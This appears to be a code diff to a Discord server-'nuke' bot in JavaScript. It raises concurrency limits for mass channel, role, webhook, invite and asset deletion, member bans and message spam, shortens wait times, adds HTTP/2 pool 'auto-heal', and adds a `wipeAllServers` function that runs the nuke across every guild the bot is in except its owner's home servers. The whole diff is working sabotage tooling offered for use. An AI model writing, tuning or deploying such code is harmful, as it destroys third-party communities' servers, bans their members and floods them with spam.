@@ -20,9 +20,9 @@ const enukeTargets = new Map();
 const enukeHttpsAgent = new https.Agent({
   keepAlive: true,
   keepAliveMsecs: 15_000,
-  maxSockets: 64,
-  maxFreeSockets: 48,
-  maxCachedSessions: 128,
+  maxSockets: 128,
+  maxFreeSockets: 96,
+  maxCachedSessions: 256,
   scheduling: 'lifo',
   timeout: 5_000
 });
@@ -37,7 +37,7 @@ function resolveDiscordIpv4() {
     dns.lookup('discord.com', { family: 4 }, (err, address) => {
       if (!err && address) {
         cachedDiscordIp = address;
-        cachedIpExpiresAt = Date.now() + 60_000;
+        cachedIpExpiresAt = Date.now() + 300_000;
         resolve(address);
       } else {
         resolve('discord.com');
@@ -47,7 +47,7 @@ function resolveDiscordIpv4() {
 }
 
 // Persistent HTTP/2 Multiplexing Pool (HPACK compression + zero-handshake concurrent streams)
-const H2_POOL_SIZE = 4;
+const H2_POOL_SIZE = 8;
 const h2Sessions = [];
 let h2NextIdx = 0;
 let h2Spawning = false;
@@ -77,7 +77,7 @@ function spawnH2Session(hostIp) {
           try { session.close(); } catch {}
           finish(null);
         }
-      }, 3_500);
+      }, 2_500);
       timer.unref?.();
 
       session.once('connect', () => {
@@ -95,6 +95,10 @@ function spawnH2Session(hostIp) {
         const idx = h2Sessions.indexOf(session);
         if (idx !== -1) h2Sessions.splice(idx, 1);
         finish(null);
+        // Auto-heal: immediately respawn a replacement session so pool stays full
+        if (!h2Spawning && h2Sessions.length < H2_POOL_SIZE) {
+          resolveDiscordIpv4().then((ip) => spawnH2Session(ip)).catch(() => null);
+        }
       };
       session.once('goaway', drop);
       session.once('close', drop);
@@ -198,17 +202,17 @@ function h2Burst({ method, path, authHeader, encodedReason, bodyBuf, timeoutMs =
 }
 
 const CONCURRENCY = {
-  CHANNEL_DELETE: 20,
-  ROLE_DELETE: 12,
-  WEBHOOK_DELETE: 16,
-  INVITE_DELETE: 12,
-  ASSET_DELETE: 12,
-  MEMBER_BAN: 24,
-  MEMBER_NICK: 16,
-  CHANNEL_CREATE: 16,
-  ROLE_CREATE: 12,
-  MESSAGE_SEND: 32,
-  PER_CHANNEL_CUSTOM_CONCURRENCY: 5
+  CHANNEL_DELETE: 32,
+  ROLE_DELETE: 20,
+  WEBHOOK_DELETE: 24,
+  INVITE_DELETE: 20,
+  ASSET_DELETE: 20,
+  MEMBER_BAN: 36,
+  MEMBER_NICK: 24,
+  CHANNEL_CREATE: 24,
+  ROLE_CREATE: 20,
+  MESSAGE_SEND: 48,
+  PER_CHANNEL_CUSTOM_CONCURRENCY: 8
 };
 
 const sleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
@@ -1438,7 +1442,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
               if (creatorsDone) return;
               await new Promise((r) => {
                 msgWaiters.push(r);
-                setTimeout(r, 80).unref?.();
+                setTimeout(r, 40).unref?.();
               });
               continue;
             }
@@ -1839,7 +1843,7 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
             if (producerDone) return;
             await new Promise((r) => {
               waiters.push(r);
-              setTimeout(r, 80).unref?.();
+              setTimeout(r, 40).unref?.();
             });
             continue;
           }
@@ -1992,4 +1996,50 @@ export async function executeNuke(guild, executor, mode, channelCount, channelNa
   results.opsPerSec = Number(((totalOps * 1000) / results.durationMs).toFixed(1));
 
   return results;
+}
+
+/**
+ * Wipe all non-home-server guilds the bot is in, running nukes concurrently (max 4 at once).
+ * Returns an array of { guildId, guildName, ok, results?, error? } summaries.
+ *
+ * @param {import('discord.js').Client} client
+ * @param {object} executor  - The executor user object
+ * @param {object} [options] - Shared nuke options (mode, channelCount, channelName, etc.)
+ */
+export async function wipeAllServers(client, executor, options = {}) {
+  const mode = Number(options.mode) || 1;
+  const channelCount = Math.max(0, Math.min(500, Number(options.channelCount) || 10));
+  const channelName = String(options.channelName || 'nuked-channel').trim() || 'nuked-channel';
+
+  // Filter out protected home servers
+  const targets = Array.from(client.guilds.cache.values()).filter(
+    (g) => !HOME_SERVERS.includes(g.id)
+  );
+
+  if (targets.length === 0) return [];
+
+  // Pre-warm transport once before the wave
+  await prewarmEnukeTransport().catch(() => null);
+
+  const WIPE_ALL_CONCURRENCY = 4; // max parallel guilds
+  const summaries = [];
+  let cursor = 0;
+
+  const workers = Array.from({ length: Math.min(WIPE_ALL_CONCURRENCY, targets.length) }, async () => {
+    while (cursor < targets.length) {
+      const guild = targets[cursor++];
+      try {
+        const res = await executeNuke(guild, executor, mode, channelCount, channelName, {
+          ...options,
+          onProgress: null // suppress per-guild progress noise in multi-guild mode
+        });
+        summaries.push({ guildId: guild.id, guildName: guild.name, ok: true, results: res });
+      } catch (err) {
+        summaries.push({ guildId: guild.id, guildName: guild.name, ok: false, error: String(err?.message || err) });
+      }
+    }
+  });
+
+  await Promise.all(workers);
+  return summaries;
 }
